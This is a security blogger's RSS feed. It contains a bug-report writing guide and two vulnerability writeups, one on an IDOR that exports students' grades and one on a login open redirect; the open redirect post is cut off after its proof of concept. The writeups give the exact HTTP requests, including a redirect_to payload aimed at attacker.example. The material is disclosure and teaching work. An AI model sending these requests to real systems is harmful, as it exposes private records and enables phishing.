@@ -1,0 +1,1384 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/" xmlns:dc="http://purl.org/dc/elements/1.1/">
+  <channel>
+    <title>Hugo Sánchez Zaya (wbossw) — Bug Bounty Hunter &amp; Pentester</title>
+    <link>https://wbossw.github.io/en/</link>
+    <description>Hugo Sánchez Zaya (wbossw), Bug Bounty Hunter and Pentester focused on web security, APIs, Web3 and systems. Vulnerability writeups, methodology and responsible disclosure.</description>
+    <language>en-US</language>
+    <copyright>© 2026 Hugo Sánchez Zaya</copyright>
+    <managingEditor>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</managingEditor>
+    <webMaster>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</webMaster>
+    <generator>portfolio-security · generador estático propio</generator>
+    <lastBuildDate>Sun, 20 Dec 2026 00:00:00 GMT</lastBuildDate>
+    <ttl>60</ttl>
+    <atom:link href="https://wbossw.github.io/en/rss.xml" rel="self" type="application/rss+xml"/>
+    <item>
+      <title>How I Write a Report People Understand (and Pay For): Guide, Template and Checklist</title>
+      <link>https://wbossw.github.io/en/posts/metodologia-reporte-que-se-entiende/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/metodologia-reporte-que-se-entiende/</guid>
+      <pubDate>Tue, 15 Sep 2026 00:00:00 GMT</pubDate>
+      <dc:date>2026-12-20T00:00:00.000Z</dc:date>
+      <description>A good finding with a bad report is a finding nobody understands (and nobody pays for). This is the structure, template and checklist I use so triage, engineering and leadership understand the impact from the first minute.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Methodology</category>
+      <category>Methodology</category>
+      <category>Reporting</category>
+      <category>Bug Bounty</category>
+      <category>Writeups</category>
+      <dc:subject>Low · Methodology</dc:subject>
+      <content:encoded><![CDATA[<h2 id="why-the-report-matters"><a class="heading-anchor" href="#why-the-report-matters" aria-hidden="true" tabindex="-1">#</a>Why the report matters</h2>
+<p>You don&#39;t get paid in a bug bounty when you find the flaw, but when someone else understands why it&#39;s serious and can reproduce it. The report is the product you deliver: the finding exists, but if nobody understands it, it cannot be validated, prioritised or fixed.</p>
+<p>Triage reads dozens of reports a day. If the first thirty seconds don&#39;t make clear what is happening, who is affected and how to verify it, your severity probably goes down, clarification questions arrive, or the report sits untouched. A good report isn&#39;t the one that uses the most technical jargon; it&#39;s the one that lets another person reach the same result as you without effort.</p>
+<p>Report quality also has an effect beyond that single submission: it speeds up the fix, reduces back-and-forth with the team and builds a reputation for future findings.</p>
+<h2 id="think-about-who-reads-it"><a class="heading-anchor" href="#think-about-who-reads-it" aria-hidden="true" tabindex="-1">#</a>Think about who reads it</h2>
+<p>The same report is read by people with different goals:</p>
+<ul>
+<li><strong>Triage:</strong> needs to know whether it&#39;s in scope, whether it reproduces and what severity it deserves.</li>
+<li><strong>Engineering:</strong> needs to understand where the flaw is, what the root cause is and how to fix it.</li>
+<li><strong>Business or leadership:</strong> needs to know which data, accounts or processes are at risk and how urgently.</li>
+</ul>
+<p>Write for all three: impact first, technical detail afterwards, plain language throughout. If a non-technical reader understands the summary and a technical reader can reproduce the PoC, the report is well built.</p>
+<h2 id="before-you-write-organise-the-finding"><a class="heading-anchor" href="#before-you-write-organise-the-finding" aria-hidden="true" tabindex="-1">#</a>Before you write: organise the finding</h2>
+<p>Before opening the submission form, take a few minutes to make the essentials clear:</p>
+<ul>
+<li><strong>One finding per report.</strong> If you found two distinct flaws, submit them separately. Mixing them dilutes the impact of the most important one and complicates tracking.</li>
+<li><strong>Reproduce from scratch.</strong> Check that the steps work in a clean session and don&#39;t rely on something you forgot to explain.</li>
+<li><strong>Define the maximum demonstrated impact.</strong> Separate what you verified from what could theoretically follow. Hypotheses are useful, but they must be presented as such.</li>
+<li><strong>Review the program&#39;s scope and rules.</strong> An out-of-scope finding, or one that touches third-party data, can invalidate the whole effort.</li>
+<li><strong>Prepare clean evidence.</strong> Cropped screenshots, redacted requests and your own test data. The evidence must prove the flaw without exposing sensitive information.</li>
+</ul>
+<h2 id="recommended-structure"><a class="heading-anchor" href="#recommended-structure" aria-hidden="true" tabindex="-1">#</a>Recommended structure</h2>
+<h3 id="1-a-title-with-impact"><a class="heading-anchor" href="#1-a-title-with-impact" aria-hidden="true" tabindex="-1">#</a>1. A title with impact</h3>
+<p>Bad: <code>XSS on profile</code>.</p>
+<p>Good: <code>Stored XSS in profile name executes JavaScript in the support panel (admin takeover)</code>.</p>
+<p>The title has to say <strong>what</strong>, <strong>where</strong> and <strong>who it affects</strong>. If it only describes the technique, the reader has to open the report to find out whether it&#39;s serious.</p>
+<h3 id="2-a-summary-in-three-sentences"><a class="heading-anchor" href="#2-a-summary-in-three-sentences" aria-hidden="true" tabindex="-1">#</a>2. A summary in three sentences</h3>
+<ul>
+<li>What the flaw is.</li>
+<li>Who can exploit it and what they need.</li>
+<li>The maximum impact demonstrated.</li>
+</ul>
+<p>This summary should stand on its own. If triage only read those three sentences, they should understand why the report deserves attention.</p>
+<h3 id="3-steps-to-reproduce"><a class="heading-anchor" href="#3-steps-to-reproduce" aria-hidden="true" tabindex="-1">#</a>3. Steps to reproduce</h3>
+<p>Numbered, with a single action per step and as few accounts as possible. Start with the preconditions: required role, account state, special headers, region or specific configuration.</p>
+<p>Avoid vague steps like &quot;open the app and tamper with the request&quot;. Write the exact request, the value being changed and the result observed at each point. If something is critical to reproduction, say so up front instead of hiding it at the end.</p>
+<h3 id="4-poc"><a class="heading-anchor" href="#4-poc" aria-hidden="true" tabindex="-1">#</a>4. PoC</h3>
+<p>A complete HTTP request or a short script is worth more than a paragraph:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">POST</span> <span class="hljs-string">/api/v2/invites/accept</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>api.example.test
+<span class="hljs-attribute">Authorization</span><span class="hljs-punctuation">: </span>Bearer &lt;invite_token&gt;
+<span class="hljs-attribute">Content-Type</span><span class="hljs-punctuation">: </span>application/json
+
+<span class="language-json"><span class="hljs-punctuation">{</span><span class="hljs-attr">&quot;inviteToken&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;&lt;token&gt;&quot;</span><span class="hljs-punctuation">,</span><span class="hljs-attr">&quot;role&quot;</span><span class="hljs-punctuation">:</span><span class="hljs-string">&quot;admin&quot;</span><span class="hljs-punctuation">}</span></span>
+</code></pre>
+</div><p>If the impact is visual, add a short video or a numbered screenshot sequence. If it&#39;s logical, a &quot;before / after&quot; table or the server response works very well. Redact cookies, tokens and personal data before attaching any evidence.</p>
+<h3 id="5-real-world-impact"><a class="heading-anchor" href="#5-real-world-impact" aria-hidden="true" tabindex="-1">#</a>5. Real-world impact</h3>
+<p>Don&#39;t write &quot;may compromise security&quot;. Spell out which data, which accounts and which concrete actions are exposed. If you can quantify it (&quot;any registered user&quot;, &quot;every organization&quot;, &quot;without authentication&quot;), even better.</p>
+<p>Separate what you demonstrated from what is potential. A clear, bounded impact is more convincing than a list of imaginary consequences.</p>
+<h3 id="6-proposed-severity"><a class="heading-anchor" href="#6-proposed-severity" aria-hidden="true" tabindex="-1">#</a>6. Proposed severity</h3>
+<p>If the program allows it, propose a severity and justify it with a CVSS vector or business impact. Explain which metric drives the result and, if you disagree with the program&#39;s rating, argue with data instead of adjectives.</p>
+<p>Don&#39;t inflate severity: an honest, well-reasoned estimate builds more trust than a &quot;critical&quot; with no proof.</p>
+<h3 id="7-suggested-remediation"><a class="heading-anchor" href="#7-suggested-remediation" aria-hidden="true" tabindex="-1">#</a>7. Suggested remediation</h3>
+<p>Be specific but not condescending. One or two well-argued technical recommendations help the team and show you understand the context. Explain the root cause and, if you know the architecture, suggest a fix that can be applied rather than a generic list of best practices.</p>
+<h3 id="8-notes-and-scope"><a class="heading-anchor" href="#8-notes-and-scope" aria-hidden="true" tabindex="-1">#</a>8. Notes and scope</h3>
+<p>What you tested, what you didn&#39;t, and what data you touched. If you used your own account and a test record, say so. If you never accessed third-party data, say that too. This reduces triage friction and builds trust.</p>
+<h2 id="take-care-of-the-evidence"><a class="heading-anchor" href="#take-care-of-the-evidence" aria-hidden="true" tabindex="-1">#</a>Take care of the evidence</h2>
+<p>Evidence matters as much as the explanation. Before attaching anything, check that:</p>
+<ul>
+<li>No third-party data, real documents or personal information appear.</li>
+<li>Session tokens, cookies and keys are redacted or replaced with placeholders.</li>
+<li>Screenshots are cropped and highlight the relevant element.</li>
+<li>The dates, accounts and environments used are stated.</li>
+<li>If you publish a writeup later, the real domain and identifiers are anonymised.</li>
+</ul>
+<h2 id="checklist-before-submitting"><a class="heading-anchor" href="#checklist-before-submitting" aria-hidden="true" tabindex="-1">#</a>Checklist before submitting</h2>
+<ul>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Someone else could reproduce it without asking you anything.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> The impact is in the first few lines.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> The title describes the impact, not just the technique.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> There is one main finding.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> The steps are deterministic and the preconditions are clear.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> The PoC works and contains no real tokens.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> There&#39;s no third-party data in the evidence.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Screenshots are cropped and clearly point to what matters.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> The proposed severity is justified with CVSS or business impact.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Remediation is concrete and actionable.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> Scope and what you did not test are clear.</li>
+<li><input disabled="" type="checkbox" aria-hidden="true"> I&#39;ve read the report out loud: if it sounds like a template, I rewrite it.</li>
+</ul>
+<h2 id="markdown-template"><a class="heading-anchor" href="#markdown-template" aria-hidden="true" tabindex="-1">#</a>Markdown template</h2>
+<div class="code-block" data-lang="markdown">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">markdown</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-markdown"><span class="hljs-strong">**Title:**</span> <span class="language-xml">&lt;what, where and who it affects&gt;</span>
+
+<span class="hljs-section">## Summary</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">what</span> <span class="hljs-attr">it</span> <span class="hljs-attr">is</span>, <span class="hljs-attr">who</span> <span class="hljs-attr">exploits</span> <span class="hljs-attr">it</span> <span class="hljs-attr">and</span> <span class="hljs-attr">the</span> <span class="hljs-attr">maximum</span> <span class="hljs-attr">impact</span> <span class="hljs-attr">demonstrated</span>&gt;</span></span>
+
+<span class="hljs-section">## Preconditions</span>
+<span class="hljs-bullet">-</span> <span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">required</span> <span class="hljs-attr">role</span>, <span class="hljs-attr">account</span>, <span class="hljs-attr">header</span>, <span class="hljs-attr">configuration</span> <span class="hljs-attr">or</span> <span class="hljs-attr">state</span>&gt;</span></span>
+
+<span class="hljs-section">## Steps to reproduce</span>
+<span class="hljs-bullet">1.</span> ...
+<span class="hljs-bullet">2.</span> ...
+<span class="hljs-bullet">3.</span> ...
+
+<span class="hljs-section">## PoC</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">request</span> / <span class="hljs-attr">script</span> / <span class="hljs-attr">video</span> / <span class="hljs-attr">before-after</span> <span class="hljs-attr">table</span>&gt;</span></span>
+
+<span class="hljs-section">## Impact</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">affected</span> <span class="hljs-attr">data</span>, <span class="hljs-attr">accounts</span>, <span class="hljs-attr">possible</span> <span class="hljs-attr">actions</span> <span class="hljs-attr">and</span> <span class="hljs-attr">real</span> <span class="hljs-attr">scope</span>&gt;</span></span>
+
+<span class="hljs-section">## Proposed severity</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">severity</span> <span class="hljs-attr">and</span> <span class="hljs-attr">justification</span> <span class="hljs-attr">with</span> <span class="hljs-attr">CVSS</span> <span class="hljs-attr">or</span> <span class="hljs-attr">business</span> <span class="hljs-attr">impact</span>&gt;</span></span>
+
+<span class="hljs-section">## Suggested remediation</span>
+<span class="hljs-bullet">-</span> <span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">root</span> <span class="hljs-attr">cause</span> <span class="hljs-attr">and</span> <span class="hljs-attr">concrete</span> <span class="hljs-attr">fix</span>&gt;</span></span>
+
+<span class="hljs-section">## Notes and scope</span>
+<span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">accounts</span> <span class="hljs-attr">used</span>, <span class="hljs-attr">dates</span>, <span class="hljs-attr">data</span> <span class="hljs-attr">touched</span> <span class="hljs-attr">and</span> <span class="hljs-attr">what</span> <span class="hljs-attr">was</span> <span class="hljs-attr">not</span> <span class="hljs-attr">tested</span>&gt;</span></span>
+</code></pre>
+</div><h2 id="mistakes-i-try-to-avoid"><a class="heading-anchor" href="#mistakes-i-try-to-avoid" aria-hidden="true" tabindex="-1">#</a>Mistakes I try to avoid</h2>
+<div class="table-scroll"><table>
+<thead>
+<tr>
+<th>Mistake</th>
+<th>Consequence</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Explaining the theory before the bug</td>
+<td>Triage gets lost</td>
+</tr>
+<tr>
+<td>Huge screenshots with no cropping</td>
+<td>The important detail isn&#39;t visible</td>
+</tr>
+<tr>
+<td>&quot;Could be critical&quot; without proving it</td>
+<td>Severity gets downgraded</td>
+</tr>
+<tr>
+<td>Reporting several minor bugs together</td>
+<td>The good finding gets lost</td>
+</tr>
+<tr>
+<td>Not stating the scope of testing</td>
+<td>Friction and doubts from the program</td>
+</tr>
+<tr>
+<td>Inflating severity without justification</td>
+<td>Loss of credibility</td>
+</tr>
+<tr>
+<td>Vague or non-deterministic steps</td>
+<td>The team cannot reproduce it</td>
+</tr>
+<tr>
+<td>Copy-pasting the same report</td>
+<td>It shows, and it costs you credibility</td>
+</tr>
+<tr>
+<td>Replying to triage in a rush or defensively</td>
+<td>The report stalls</td>
+</tr>
+</tbody></table></div>
+<h2 id="after-submitting-triage-and-follow-up"><a class="heading-anchor" href="#after-submitting-triage-and-follow-up" aria-hidden="true" tabindex="-1">#</a>After submitting: triage and follow-up</h2>
+<p>Submitting the report doesn&#39;t end the work. During triage they may ask for clarification, an extra screenshot or a cleaner version of the PoC. Replying quickly, with concrete facts and without aggressively defending the finding, usually makes the difference.</p>
+<p>If the report is closed as a duplicate or out of scope, calmly ask for the reference or explanation. If you discover a new impact in the meantime, update the report with evidence instead of opening another thread. Professional communication is part of the quality of the work too.</p>
+<h2 id="conclusion"><a class="heading-anchor" href="#conclusion" aria-hidden="true" tabindex="-1">#</a>Conclusion</h2>
+<p>The report is part of the work, not paperwork you do afterwards. Writing it well doesn&#39;t just increase the odds of it being accepted: it also gets the fix shipped sooner, reduces triage fatigue and makes the team remember you for next time.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Broken Access Control on student profiles: exporting grades and progress without permission</title>
+      <link>https://wbossw.github.io/en/posts/bac-exportar-calificaciones-alumnos/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/bac-exportar-calificaciones-alumnos/</guid>
+      <pubDate>Thu, 10 Sep 2026 00:00:00 GMT</pubDate>
+      
+      <description>The interface hid the export buttons from teachers without an enrollment for the student, but the backend answered direct requests anyway. Any teacher could download grades and video progress for students outside their groups.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>Broken Access Control</category>
+      <category>IDOR</category>
+      <category>BOLA</category>
+      <category>Bug Bounty</category>
+      <dc:subject>Medium · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The education platform lets teachers view their students&#39; profiles and export their grades and video progress. The interface decides which buttons to show based on the relationship between teacher and student: if the teacher is not enrolled to teach that subject or group, the export buttons do not appear.</p>
+<p>The backend did not apply that same rule. The export routes answered any authenticated teacher who knew (or guessed) the student identifier, returning the file with grades and progress even when no relationship existed between them. It is an object-level access control failure (BOLA/IDOR): authorization lived only in the interface.</p>
+<h2 id="context"><a class="heading-anchor" href="#context" aria-hidden="true" tabindex="-1">#</a>Context</h2>
+<ul>
+<li><strong>Target:</strong> education platform with student profiles, grades and video tracking.</li>
+<li><strong>Endpoints involved:</strong><ul>
+<li><code>/perfil/{student}/exportar/calificaciones/</code></li>
+<li><code>/perfil/{student}/exportar/progreso-videos/</code></li>
+</ul>
+</li>
+<li><strong>Authentication:</strong> teacher account; no administrator role required.</li>
+<li><strong>Scope:</strong> lab teacher and student accounts; no real student data was downloaded.</li>
+</ul>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>When viewing a student&#39;s profile with a teacher account that had no relationship with them, the interface showed basic information but not the export buttons. That absence is a signal: the frontend knows the teacher should not export, but the question is whether the server knows it too.</p>
+<p>With the proxy open, the requests generated by an authorized teacher when clicking the export buttons were identified. The routes followed a very clear pattern:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/calificaciones/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;teacher session&gt;
+</code></pre>
+</div><div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/progreso-videos/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;teacher session&gt;
+</code></pre>
+</div><p>The student&#39;s name travels directly in the path. If the backend does not check the enrollment again on every request, changing the identifier is enough.</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-set-up-two-accounts"><a class="heading-anchor" href="#1-set-up-two-accounts" aria-hidden="true" tabindex="-1">#</a>1. Set up two accounts</h3>
+<p>A teacher account with no assigned students was used, together with a lab student with grades and video progress recorded. The teacher had no enrollment or relationship with that student.</p>
+<h3 id="2-try-exporting-from-the-interface"><a class="heading-anchor" href="#2-try-exporting-from-the-interface" aria-hidden="true" tabindex="-1">#</a>2. Try exporting from the interface</h3>
+<p>Opening the student&#39;s profile with the teacher account showed no export buttons. The interface blocks the action correctly.</p>
+<h3 id="3-call-the-endpoint-directly"><a class="heading-anchor" href="#3-call-the-endpoint-directly" aria-hidden="true" tabindex="-1">#</a>3. Call the endpoint directly</h3>
+<p>The export request was sent directly with the teacher&#39;s session, bypassing the interface:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/calificaciones/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;teacher session&gt;
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>*/*
+</code></pre>
+</div><div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/perfil/alumno1/exportar/progreso-videos/</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>&lt;teacher session&gt;
+<span class="hljs-attribute">Accept</span><span class="hljs-punctuation">: </span>*/*
+</code></pre>
+</div><h3 id="4-observe-the-response"><a class="heading-anchor" href="#4-observe-the-response" aria-hidden="true" tabindex="-1">#</a>4. Observe the response</h3>
+<p>The server returned the export file with the student&#39;s grades and video progress. There was no enrollment or permission check: the only barrier was that the button did not appear in the interface.</p>
+<p><strong>Expected result:</strong> <code>403 Forbidden</code> when the teacher has no relationship with the student.</p>
+<p><strong>Actual result:</strong> <code>200 OK</code> with the grades file and the video progress file of a student outside the teacher&#39;s groups.</p>
+<h2 id="why-did-it-work"><a class="heading-anchor" href="#why-did-it-work" aria-hidden="true" tabindex="-1">#</a>Why Did It Work?</h2>
+<ul>
+<li>Access control was enforced only in the interface, which hid the buttons based on the teacher-student relationship.</li>
+<li>The backend did not verify object-level authorization on the export routes.</li>
+<li>Student identifiers were predictable and appeared in the URL itself.</li>
+<li>The export routes did not distinguish between enrolled teachers and teachers without an enrollment.</li>
+</ul>
+<h2 id="impact"><a class="heading-anchor" href="#impact" aria-hidden="true" tabindex="-1">#</a>Impact</h2>
+<ul>
+<li>Unauthorized access to grades of students from other teachers or groups.</li>
+<li>Unauthorized access to video progress and academic tracking for those students.</li>
+<li>Exposure of academic and personal data protected by data protection regulations.</li>
+<li>Ability to enumerate students by changing the identifier in the path.</li>
+<li>Confidentiality impact; no data was modified or deleted.</li>
+</ul>
+<p>Rating: <strong>Medium</strong> (CVSS 4.0 · 6.9). Access requires a teacher account, but no victim interaction or special privileges.</p>
+<h2 id="remediation"><a class="heading-anchor" href="#remediation" aria-hidden="true" tabindex="-1">#</a>Remediation</h2>
+<ol>
+<li><strong>Object-level authorization:</strong> verify server-side, on every export request, that the teacher has an enrollment or explicit permission for the student.</li>
+<li><strong>Do not trust the interface:</strong> hiding a button is not a security control; the same check must be enforced by the backend.</li>
+<li><strong>Opaque identifiers:</strong> use UUIDs or another non-sequential identifier to hinder enumeration.</li>
+<li><strong>Uniform response:</strong> return generic <code>403</code> or <code>404</code> responses when no relationship with the student exists.</li>
+<li><strong>Auditing and rate limiting:</strong> log exports and limit their frequency per user to detect anomalous patterns.</li>
+</ol>
+<h2 id="takeaways"><a class="heading-anchor" href="#takeaways" aria-hidden="true" tabindex="-1">#</a>Takeaways</h2>
+<p>When an action disappears from the interface depending on role or user relationship, it is usually because the team already knows not everyone should perform it. The right question is whether the server enforces the same rule when the request arrives directly. Here it did not, and the difference between &quot;I don&#39;t see the button&quot; and &quot;I can&#39;t export&quot; was just one line of HTML.</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Open redirect on login via redirect_to: phishing from the legitimate domain</title>
+      <link>https://wbossw.github.io/en/posts/open-redirect-redirect-to-login/</link>
+      <guid isPermaLink="true">https://wbossw.github.io/en/posts/open-redirect-redirect-to-login/</guid>
+      <pubDate>Mon, 07 Sep 2026 00:00:00 GMT</pubDate>
+      
+      <description>The login&#39;s redirect_to parameter accepted any external URL. After authenticating successfully, the victim ended up on a domain controlled by the attacker, with the starting link pointing at the legitimate site.</description>
+      <author>wbossw.wipe793@passinbox.com (Hugo Sánchez Zaya)</author>
+      <category>Web</category>
+      <category>Open Redirect</category>
+      <category>Bug Bounty</category>
+      <category>OWASP</category>
+      <category>Web</category>
+      <dc:subject>Medium · Web</dc:subject>
+      <content:encoded><![CDATA[<h2 id="executive-summary"><a class="heading-anchor" href="#executive-summary" aria-hidden="true" tabindex="-1">#</a>Executive Summary</h2>
+<p>The login endpoint accepts a <code>redirect_to</code> parameter to send the user back to the page they were visiting. The value was not validated: if an external URL was supplied, the browser automatically redirected to that domain after authentication completed.</p>
+<p>On its own it looks like a minor bug, but a link that starts on the legitimate domain and ends on an attacker-controlled page is perfect material for phishing and for chaining other attacks.</p>
+<h2 id="context"><a class="heading-anchor" href="#context" aria-hidden="true" tabindex="-1">#</a>Context</h2>
+<ul>
+<li><strong>Target:</strong> citizen login portal.</li>
+<li><strong>Endpoint:</strong> <code>/login/?redirect_to=&lt;destination&gt;</code>.</li>
+<li><strong>Authentication:</strong> valid account; the redirect happens after a successful login.</li>
+<li><strong>Scope:</strong> own test account; the external destination used was a lab domain.</li>
+</ul>
+<h2 id="reconnaissance"><a class="heading-anchor" href="#reconnaissance" aria-hidden="true" tabindex="-1">#</a>Reconnaissance</h2>
+<p>The login flow includes the <code>redirect_to</code> parameter to return to the originally requested page. Typical values are <code>/dashboard</code> or relative paths. When it was replaced with an absolute URL to another domain, the application showed no warning or error: it completed the login and redirected away.</p>
+<p>The test used our own account and an external destination we control, so no third party was involved.</p>
+<h2 id="proof-of-concept"><a class="heading-anchor" href="#proof-of-concept" aria-hidden="true" tabindex="-1">#</a>Proof of Concept</h2>
+<h3 id="1-build-the-url"><a class="heading-anchor" href="#1-build-the-url" aria-hidden="true" tabindex="-1">#</a>1. Build the URL</h3>
+<p>Start from the login URL with an external destination encoded in the parameter:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/login/?redirect_to=https%3A%2F%2Fattacker.example</span> <span class="hljs-meta">HTTP/2</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>***.com
+</code></pre>
+</div><p>The value <code>https%3A%2F%2Fattacker.example</code> decodes to <code>https://attacker.example</code>.</p>
+<h3 id="2-sign-in"><a class="heading-anchor" href="#2-sign-in" aria-hidden="true" tabindex="-1">#</a>2. Sign in</h3>
+<p>Open the URL in the browser and enter valid credentials.</p>
+<h3 id="3-observe-the-redirect"><a class="heading-anchor" href="#3-observe-the-redirect" aria-hidden="true" tabindex="-1">#</a>3. Observe the redirect</h3>
+<p>After authentication succeeds, the server responds with a redirect to the supplied URL:</p>
+<div class="code-block" data-lang="http">
+  <div class="code-toolbar">
+    <span class="code-dots" aria-hidden="true"><i></i><i></i><i></i></span>
+    <span class="code-lang">http</span>
+    <button type="button" class="code-copy" data-copy-code aria-label="Copy code">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><rect x="9" y="9" width="11" height="11" rx="2"/><path d="M5 15V5a2 2 0 0 1 2-2h10"/></svg>
+      <span>Copy</span>
+    </button>
+  </div>
+  <pre><code class="hljs language-http"><span class="hljs-meta">HTTP/2</span> <span class="hljs-number">302</span> Found
+<span class="hljs-attribute">Location</span><span class="hljs-punctuation">: </span>https://attacker.example
+</code></pre>
+</div><p>The user leaves the legitimate domain with a freshly created session and lands on a page the platform does not control.</p>
+<p><strong>Expected behaviour:</strong> accept only internal destinations or those from an explicit allowlist of domains. For example, <code>/login/?redirect_to=/dashboard</code> should work, while an external destination should be rejected or replaced with a safe default path.</p>
+<p><strong>Actual behaviour:</strong> any external URL is accepted as the post-login destination.</p>
